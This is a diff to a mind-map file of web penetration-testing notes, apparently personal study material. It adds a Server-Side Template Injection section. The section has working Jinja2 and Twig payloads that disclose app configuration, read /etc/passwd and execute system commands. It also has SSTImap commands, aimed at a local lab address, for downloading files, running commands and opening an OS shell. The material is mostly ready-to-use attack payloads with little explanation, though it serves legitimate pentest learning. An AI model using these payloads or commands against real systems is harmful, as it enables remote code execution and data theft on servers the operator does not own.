@@ -3,7 +3,7 @@
 <bookmarks/>
 <node TEXT="Web Penetration Tester" FOLDED="false" ID="ID_696401721" CREATED="1610381621824" MODIFIED="1793517364223" STYLE="oval">
 <font SIZE="18"/>
-<hook NAME="MapStyle" zoom="0.82644624">
+<hook NAME="MapStyle" zoom="0.9090909">
     <properties edgeColorConfiguration="#808080ff,#ff0000ff,#0000ffff,#00ff00ff,#ff00ffff,#00ffffff,#7c0000ff,#00007cff,#007c00ff,#7c007cff,#007c7cff,#7c7c00ff" show_icon_for_attributes="true" auto_compact_layout="true" show_tags="UNDER_NODES" associatedTemplateLocation="template:/standard-1.6.mm" show_note_icons="true" fit_to_viewport="false" show_icons="BESIDE_NODES" showTagCategories="false"/>
     <tags category_separator="::"/>
 
@@ -1328,6 +1328,73 @@
 </node>
 <node TEXT="Blind SSRF" ID="ID_1483396676" CREATED="1797428079647" MODIFIED="1797428081073">
 <node TEXT="Used for enumeration" ID="ID_1046193438" CREATED="1797428084041" MODIFIED="1797428091034"/>
+</node>
+</node>
+</node>
+<node TEXT="SSTI" ID="ID_1746163876" CREATED="1797473281469" MODIFIED="1797473283557">
+<node TEXT="Identification" ID="ID_1765937890" CREATED="1797474494866" MODIFIED="1797474498637">
+<node TEXT="${{&lt;%[%&apos;&quot;}}%\." ID="ID_1584012955" CREATED="1797474856586" MODIFIED="1797474858085"/>
+<node TEXT="Identifying the Template Engine (đúng lên sai xuống)" ID="ID_475695943" CREATED="1797474956128" MODIFIED="1797476643937">
+<node TEXT="" ID="ID_1810372234" CREATED="1797475227489" MODIFIED="1797475235525">
+<hook URI="diagram.png" SIZE="0.41666666" NAME="ExternalObject"/>
+</node>
+</node>
+</node>
+<node TEXT="Exploitation" ID="ID_347603587" CREATED="1797476676514" MODIFIED="1797476678939">
+<node TEXT="Jinja2" ID="ID_1000795882" CREATED="1797476687917" MODIFIED="1797476689455">
+<node TEXT="commonly used in Python web frameworks such as Flask or Django" ID="ID_1835348949" CREATED="1797490352448" MODIFIED="1797490353796"/>
+<node TEXT="Flask" ID="ID_459624960" CREATED="1797490382756" MODIFIED="1797490383527">
+<node TEXT="Information Disclosure" ID="ID_1681532060" CREATED="1797490422212" MODIFIED="1797490424163">
+<node TEXT="obtain the web application&apos;s configuration" ID="ID_829684701" CREATED="1797490464117" MODIFIED="1797490465719">
+<node TEXT="{{ config.items() }}" ID="ID_1526654682" CREATED="1797490476165" MODIFIED="1797490477252"/>
+</node>
+<node TEXT="dump all available built-in functions" ID="ID_1135829731" CREATED="1797490986700" MODIFIED="1797490987106">
+<node TEXT="{{ self.__init__.__globals__.__builtins__ }}" ID="ID_236892478" CREATED="1797490993999" MODIFIED="1797490995061"/>
+</node>
+<node TEXT="Local File Inclusion (LFI)" ID="ID_848537958" CREATED="1797491008740" MODIFIED="1797491009741">
+<node TEXT="{{ self.__init__.__globals__.__builtins__.open(&quot;/etc/passwd&quot;).read() }}" ID="ID_614734241" CREATED="1797491185590" MODIFIED="1797491224916"/>
+</node>
+</node>
+<node TEXT="Remote Code Execution (RCE)" ID="ID_452145026" CREATED="1797491243565" MODIFIED="1797491244082">
+<node TEXT="{{ self.__init__.__globals__.__builtins__.__import__(&apos;os&apos;).popen(&apos;id&apos;).read() }}" ID="ID_1654142997" CREATED="1797491259810" MODIFIED="1797491261188"/>
+</node>
+</node>
+</node>
+<node TEXT="Twig" ID="ID_254614711" CREATED="1797491471193" MODIFIED="1797491471995">
+<node TEXT="is a template engine for the PHP programming language" ID="ID_646433811" CREATED="1797491493286" MODIFIED="1797491494639"/>
+<node TEXT="Information Disclosure" ID="ID_1640625013" CREATED="1797491506051" MODIFIED="1797491506672">
+<node TEXT="obtain information about the current template" ID="ID_1338707666" CREATED="1797491526568" MODIFIED="1797491530712">
+<node TEXT="{{ _self }}" ID="ID_572563324" CREATED="1797491538297" MODIFIED="1797491539840"/>
+</node>
+</node>
+<node TEXT="Local File Inclusion (LFI)" ID="ID_1143017347" CREATED="1797491553984" MODIFIED="1797491555074">
+<node TEXT="{{ &quot;/etc/passwd&quot;|file_excerpt(1,-1) }}" ID="ID_174747589" CREATED="1797491592633" MODIFIED="1797491593852"/>
+</node>
+<node TEXT="Remote Code Execution (RCE)" ID="ID_1655841266" CREATED="1797491608653" MODIFIED="1797491610399">
+<node TEXT="{{ [&apos;id&apos;] | filter(&apos;system&apos;) }}" ID="ID_475874991" CREATED="1797491619929" MODIFIED="1797491621274"/>
+</node>
+</node>
+<node TEXT="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/README.md" ID="ID_1350603115" CREATED="1797491634078" MODIFIED="1797491635479"/>
+</node>
+</node>
+<node TEXT="SSTI Tools" ID="ID_42031200" CREATED="1797492201736" MODIFIED="1797492202808">
+<node TEXT="SSTImap" ID="ID_1956448962" CREATED="1797492382760" MODIFIED="1797492384150">
+<node TEXT="https://github.com/vladko312/SSTImap" ID="ID_670163346" CREATED="1797492395154" MODIFIED="1797492396248"/>
+<node TEXT="Installation" ID="ID_335025238" CREATED="1797492396688" MODIFIED="1797492400523">
+<node TEXT="git clone https://github.com/vladko312/SSTImap" ID="ID_723653803" CREATED="1797492407658" MODIFIED="1797492409009"/>
+<node TEXT="cd SSTImap" ID="ID_366659140" CREATED="1797492414894" MODIFIED="1797492415394"/>
+<node TEXT="pip3 install -r requirements.txt" ID="ID_812353465" CREATED="1797492422266" MODIFIED="1797492422857"/>
+<node TEXT="python3 sstimap.py" ID="ID_1672090851" CREATED="1797492428083" MODIFIED="1797492428460"/>
+</node>
+<node TEXT="python3 sstimap.py -u http://172.17.0.2/index.php?name=test" ID="ID_765947126" CREATED="1797492450755" MODIFIED="1797492451738"/>
+<node TEXT="download a remote file to local machine" ID="ID_533432693" CREATED="1797492533858" MODIFIED="1797492545635">
+<node TEXT="python3 sstimap.py -u http://172.17.0.2/index.php?name=test -D &apos;/etc/passwd&apos; &apos;./passwd&apos;" ID="ID_435708649" CREATED="1797492546447" MODIFIED="1797492547639"/>
+</node>
+<node TEXT="execute a system command" ID="ID_1645769205" CREATED="1797492567116" MODIFIED="1797492567570">
+<node TEXT="python3 sstimap.py -u http://172.17.0.2/index.php?name=test -S id" ID="ID_105141709" CREATED="1797492576886" MODIFIED="1797492578593"/>
+</node>
+<node TEXT="obtain an interactive shell" ID="ID_1196145879" CREATED="1797492600611" MODIFIED="1797492601536">
+<node TEXT="python3 sstimap.py -u http://172.17.0.2/index.php?name=test --os-shell" ID="ID_1082649268" CREATED="1797492608381" MODIFIED="1797492611941"/>
 </node>
 </node>
 </node>
